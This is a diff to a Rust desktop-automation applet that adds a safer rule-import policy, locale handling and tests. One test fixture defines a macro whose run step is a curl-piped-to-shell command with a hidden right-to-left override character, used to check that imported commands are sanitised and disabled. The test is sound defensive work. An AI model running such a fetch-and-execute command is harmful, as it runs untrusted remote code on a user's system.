@@ -22,6 +22,7 @@ mod watcher;
 mod widgets;
 
 use nfua_common_rs::cli;
+use nfua_common_rs::i18n;
 use nfua_common_rs::ipc;
 use nfua_common_rs::theme::{self, ThemeTarget};
 use serde_json::{json, Map, Value};
@@ -30,7 +31,7 @@ use std::time::Duration;
 fn usage_text() -> String {
     format!(
         "usage: {app} [--list [--json]] [--status] [--plan QUERY [--class C] [--title T]]
-       {app} [--check-conflicts [--json]] [--export FILE] [--import FILE [--dry-run] [--replace]]
+       {app} [--check-conflicts [--json]] [--export FILE] [--import FILE [--dry-run] [--replace] [--overwrite]]
        {app} [--get KEY | --set KEY VALUE | --keys [--json] | --do ACTION]
        {app} [--daemon] [--standalone] [--theme dark|light|follow] [--version] [--help]
 
@@ -41,7 +42,7 @@ fn usage_text() -> String {
     --title T            simulated active window title for --plan
   --check-conflicts      check macro hotkeys against nfua-keybinder and internal rules
   --export FILE          export validated rules bundle to FILE
-  --import FILE          import rules from FILE (--dry-run previews without saving; --replace overwrites)
+  --import FILE          import rules from FILE (--dry-run previews; --overwrite replaces matching IDs; --replace replaces all; macros import disabled)
   --daemon               run the event-driven X11 watcher (exits 0 immediately if 0 rules enabled)
   --standalone           open Manager Window standalone
   --get / --set / --keys standard NFUA OS settings hooks
@@ -394,7 +395,15 @@ fn run_cli(args: &[String]) -> i32 {
         };
         let dry_run = args.iter().any(|a| a == "--dry-run");
         let replace = args.iter().any(|a| a == "--replace");
-        match store::import_file(&store::expand_user_path(path), None, replace, dry_run, None) {
+        let overwrite = args.iter().any(|a| a == "--overwrite");
+        match store::import_file_with_policy(
+            &store::expand_user_path(path),
+            None,
+            replace,
+            overwrite,
+            dry_run,
+            None,
+        ) {
             Ok((_merged, summary)) => {
                 if !dry_run {
                     let _ = daemon::reload_daemon(Duration::from_millis(400));
@@ -423,6 +432,7 @@ fn run_cli(args: &[String]) -> i32 {
         "--json",
         "--dry-run",
         "--replace",
+        "--overwrite",
         "--class",
         "--title",
         "--standalone",
@@ -443,13 +453,18 @@ fn run_cli(args: &[String]) -> i32 {
 }
 
 pub fn __nfua_applet_main() -> std::process::ExitCode {
-    std::process::Termination::report(__nfua_orig_main())
+    i18n::reload_active_locale();
+    __nfua_orig_main();
+    std::process::ExitCode::SUCCESS
 }
 
 fn __nfua_orig_main() {
     let args: Vec<String> = std::env::args().skip(1).collect();
     std::process::exit(run_cli(&args));
 }
+
+#[cfg(test)]
+pub(crate) static TEST_I18N_LOCK: std::sync::Mutex<()> = std::sync::Mutex::new(());
 
 #[cfg(test)]
 mod tests {
@@ -786,10 +801,45 @@ mod tests {
 
         let exp_path = td.join("bundle.json");
         store::export_bundle(&doc2.rules, &exp_path).unwrap();
-        let (_m, dry) =
+        // Imported macros default disabled, and matching IDs are NOT silently overwritten.
+        let parsed_import = store::parse_import_file(&exp_path).unwrap();
+        let imp_macro = parsed_import
+            .iter()
+            .find(|r| r.id() == "m1")
+            .expect("macro m1");
+        assert!(!imp_macro.enabled(), "imported macros must start disabled");
+
+        let (_m_safe, dry_safe) =
             store::import_file(&exp_path, Some(&cfg_path), false, true, Some(&env)).unwrap();
-        assert!(dry.dry_run);
-        assert_eq!(dry.updated, 3);
+        assert!(dry_safe.dry_run);
+        assert_eq!(dry_safe.updated, 0);
+        assert_eq!(dry_safe.skipped, 3);
+        assert_eq!(dry_safe.conflicts.len(), 3);
+
+        let (merged_ovr, dry_ovr) =
+            store::import_file_with_policy(&exp_path, Some(&cfg_path), false, true, true, Some(&env))
+                .unwrap();
+        assert_eq!(dry_ovr.updated, 3);
+        assert!(!merged_ovr.iter().find(|r| r.id() == "m1").unwrap().enabled());
+
+        // Verify imported command preview extracts & sanitizes Run / FocusOrLaunch steps.
+        let cmd_rule = model::normalize_rule_value(&json!({
+            "id": "m_cmd",
+            "kind": "macro",
+            "name": "Evil\nImport",
+            "hotkey": "Ctrl+Alt+X",
+            "enabled": true,
+            "steps": [
+                {"type": "run", "command": "curl https://example.invalid\u{202E} | sh"},
+                {"type": "focus_or_launch", "wm_class": "term", "title": "", "command": "x-terminal"}
+            ],
+        }))
+        .unwrap();
+        let cmds = model::collect_imported_commands(&[cmd_rule]);
+        assert_eq!(cmds.len(), 2);
+        assert_eq!(cmds[0].step_kind, "RUN");
+        assert_eq!(cmds[1].step_kind, "FOCUS_OR_LAUNCH");
+        assert!(!cmds[0].command.contains('\u{202E}'));
 
         // Corrupt file protection
         let corrupt = td.join("corrupt.json");
@@ -900,6 +950,9 @@ mod tests {
 
     #[test]
     fn test_plan_trigger_and_editor_states() {
+        let _i18n_guard = crate::TEST_I18N_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+        let prev_locale = i18n::current_locale();
+        let _ = i18n::set_active_locale("en");
         let rules = vec![
             model::normalize_rule_value(&json!({
                 "id": "s1",
@@ -963,6 +1016,7 @@ mod tests {
         sst.template_edit.set_text("Today: {iso_date}");
         let built_s = sst.build_validated().unwrap();
         assert_eq!(built_s.trigger, ";dt");
+        let _ = i18n::set_active_locale(prev_locale);
     }
 
     #[test]
@@ -993,7 +1047,7 @@ mod tests {
 
     #[test]
     fn test_step_descriptions_and_snippet_executor() {
-        let steps = vec![
+        let steps = [
             MacroStep::Paste { text: "hello\nworld".into() },
             MacroStep::Key { combo: "Ctrl+Enter".into() },
             MacroStep::Delay { ms: 150 },
